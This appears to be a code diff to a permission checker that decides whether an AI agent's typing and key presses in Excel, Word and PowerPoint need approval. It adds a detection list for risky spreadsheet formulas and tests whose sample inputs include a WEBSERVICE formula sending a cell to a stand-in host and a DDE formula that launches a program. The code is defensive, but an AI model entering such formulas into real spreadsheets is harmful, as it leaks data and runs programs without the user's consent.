@@ -212,6 +212,8 @@ pub fn judge(a: &Action, origin: Origin, mode: Mode, t: &Target, perms: &Permiss
         Drag { from, to } if (from.0 - to.0).abs().max((from.1 - to.1).abs()) > if app(t) == "mspaint" { 3 } else { 40 } && !same_button(t) => drags(t).map_or(Verdict::Allow, |r| ask(format!("Drag {r}{}", on(&t.window)))),
         // A drag presses and lets go too, so one that does not move is a click.
         Click { .. } | InvokeElement { .. } | Drag { .. } => presses(t, !matches!(a, InvokeElement { .. })).map_or(Verdict::Allow, |r| ask(format!("Click {r}{}", on(&t.window)))),
+        // In a sheet a tab and a line break only go to the next cell. A formula can fetch an address or start a program.
+        TypeText { text } if sheet(t) => if reaches_out(text) { ask(format!("Enter a formula that can reach outside this file{}", on(&t.window))) } else { Verdict::Allow },
         // A tab moves to the next field, which may be a password field nobody checked.
         TypeText { text } | SetElementText { text, .. } if text.contains('\t') => deny("typed text cannot contain tabs; fill one field at a time"),
         TypeText { text } | SetElementText { text, .. } if t.element.as_ref().is_none_or(|e| e.role != "document") && autostart(text) =>
@@ -323,10 +325,18 @@ fn drags(t: &Target) -> Option<String> {
     (!scrolls && app(t) == "explorer" || commits(&e.name) || commits(&end.name)).then(|| format!("\"{}\" to \"{}\"", e.name, end.name))
 }
 
+/// The cells of Excel, and not one of its dialogs, which have titles of their own.
+fn sheet(t: &Target) -> bool { app(t) == "excel" && !on_button(t) && t.window.as_ref().is_some_and(|w| w.title.ends_with(" - Excel")) }
+/// The page of a Word file or a slide.
+fn paper(t: &Target) -> bool { !on_button(t) && t.window.as_ref().is_some_and(|w| w.app == "winword" && w.title.ends_with(" - Word") || w.app == "powerpnt" && w.title.ends_with(" - PowerPoint")) }
+fn reaches_out(text: &str) -> bool {
+    text.split(['\t', '\n', '\r']).map(|c| c.trim_start().to_lowercase()).filter(|c| c.starts_with(['=', '+', '-', '@']))
+        .any(|c| c.contains('|') || c.contains("://") || c.contains("\\\\") || ["webservice", "hyperlink", "image(", "call(", "register", "rtd(", "exec(", "import"].iter().any(|f| c.contains(f)))
+}
 /// The page of a mail or chat site is no text field: single letters are its shortcuts.
 fn in_text(t: &Target) -> bool {
     let page = BROWSERS.contains(&app(t)) && t.window.as_ref().is_some_and(messaging);
-    t.element.as_ref().is_some_and(|e| matches!(e.role.as_str(), "edit" | "combobox") || e.role == "document" && !page)
+    sheet(t) || paper(t) || t.element.as_ref().is_some_and(|e| matches!(e.role.as_str(), "edit" | "combobox") || e.role == "document" && !page)
 }
 /// A letter there can press another button of the same dialog, such as Yes.
 fn on_button(t: &Target) -> bool { t.element.as_ref().is_some_and(|e| PRESSABLE.contains(&e.role.as_str()) || matches!(e.role.as_str(), "checkbox" | "radiobutton")) }
@@ -350,6 +360,8 @@ pub fn address_bar<'a>(w: &WindowInfo, elements: &'a [UiElement]) -> Option<&'a 
 /// Enter submits, runs or sends in most places, so only the places where it is known to do less go without a question.
 /// `typed` is what goes in before it.
 fn harmless_enter(t: &Target, typed: &str) -> bool {
+    // On the start screen of Office it opens the file that is marked, usually an empty one.
+    if sheet(t) || paper(t) || t.window.as_ref().is_some_and(|w| matches!((w.app.as_str(), w.title.as_str()), ("powerpnt", "PowerPoint") | ("winword", "Word") | ("excel", "Excel"))) { return true; }
     let (Some(w), Some(e)) = (&t.window, &t.element) else { return false };
     let (browser, name) = (BROWSERS.contains(&w.app.as_str()), e.name.to_lowercase());
     let field = matches!(e.role.as_str(), "edit" | "combobox");
@@ -392,7 +404,7 @@ fn harmless_keys(k: &[String], t: &Target) -> bool {
     let moves = matches!(m, "up" | "down" | "left" | "right" | "arrowup" | "arrowdown" | "arrowleft" | "arrowright" | "home" | "end" | "pageup" | "pgup" | "page_up" | "pagedown" | "pgdn" | "page_down" | "tab" | "esc");
     match (is("ctrl"), is("alt"), is("win"), is("shift")) {
         (false, false, false, _) => moves || matches!(m, "space" | "f1" | "f2" | "f3" | "f6" | "f11" | "capslock" | "printscreen" | "prtsc" | "volumeup" | "volumedown" | "volumemute" | "playpause" | "nexttrack" | "previoustrack")
-            || m == "f5" && (browser || files || app(t) == "powerpnt") || m == "f4" && app(t) == "excel" || matches!(m, "backspace" | "delete") && in_text(t) && !files
+            || m == "f5" && (browser || files || app(t) == "powerpnt") || m == "f4" && app(t) == "excel" || m == "f12" && matches!(app(t), "excel" | "winword" | "powerpnt") || matches!(m, "backspace" | "delete") && in_text(t) && !files
             || (m.chars().count() == 1 || matches!(m, "plus" | "minus")) && (in_text(t) || !chat && !on_button(t)),
         (true, false, false, false) => moves || matches!(m, "a" | "c" | "z" | "y" | "f") || !files && matches!(m, "v" | "x") || in_text(t) && matches!(m, "b" | "i" | "u" | "k" | "backspace" | "delete")
             || (browser || !chat) && (matches!(m, "t" | "n" | "w" | "l" | "r" | "g" | "h" | "o" | "p" | "s" | "e" | "+" | "-" | "=" | "plus" | "minus") || m.len() == 1 && m.as_bytes()[0].is_ascii_digit()) || browser && m == "j",
@@ -427,6 +439,20 @@ mod tests {
         assert_eq!(agent(click(), &at("chrome", "Gmail", "button", "Compose")), Verdict::Allow);
         assert_eq!(agent(click(), &at("chrome", "Blog", "hyperlink", "Postcards")), Verdict::Allow);
         assert!(asks(agent(click(), &at("chrome", "Shop", "button", ""))));
+    }
+
+    #[test]
+    fn cells_are_filled_without_asking_but_formulas_that_reach_out_are_not() {
+        let cell = || Target { element: None, ..at("excel", "Book1 - Excel", "", "") };
+        let typed = |s: &str, t: &Target| agent(Action::TypeText { text: s.into() }, t);
+        for s in ["Name\tMarks\nAsha\t81\nRavi\t67", "=AVERAGE(B2:B4)\n", "-5\t+3"] { assert_eq!(typed(s, &cell()), Verdict::Allow, "{s}"); }
+        for k in ["enter", "ctrl+g", "ctrl+b", "f12"] { assert_eq!(agent(key(k), &cell()), Verdict::Allow, "{k}"); }
+        for s in ["=WEBSERVICE(\"http://x.example/?\"&A1)", "1\t=cmd|'/c calc'!A1", "@SUM(1)|x"] { assert!(asks(typed(s, &cell())), "{s}"); }
+        assert_eq!(typed("My Holiday\nDay 1", &Target { element: None, ..at("winword", "Document1 - Word", "", "") }), Verdict::Allow);
+        assert_eq!(agent(key("enter"), &Target { element: None, ..at("powerpnt", "PowerPoint", "", "") }), Verdict::Allow);
+        // A dialog of Excel is no sheet.
+        assert!(denies(typed("a\tb", &at("excel", "Save As", "edit", "File name:"))));
+        assert!(asks(typed("y", &at("excel", "Book1 - Excel", "button", "Yes"))));
     }
 
     #[test]
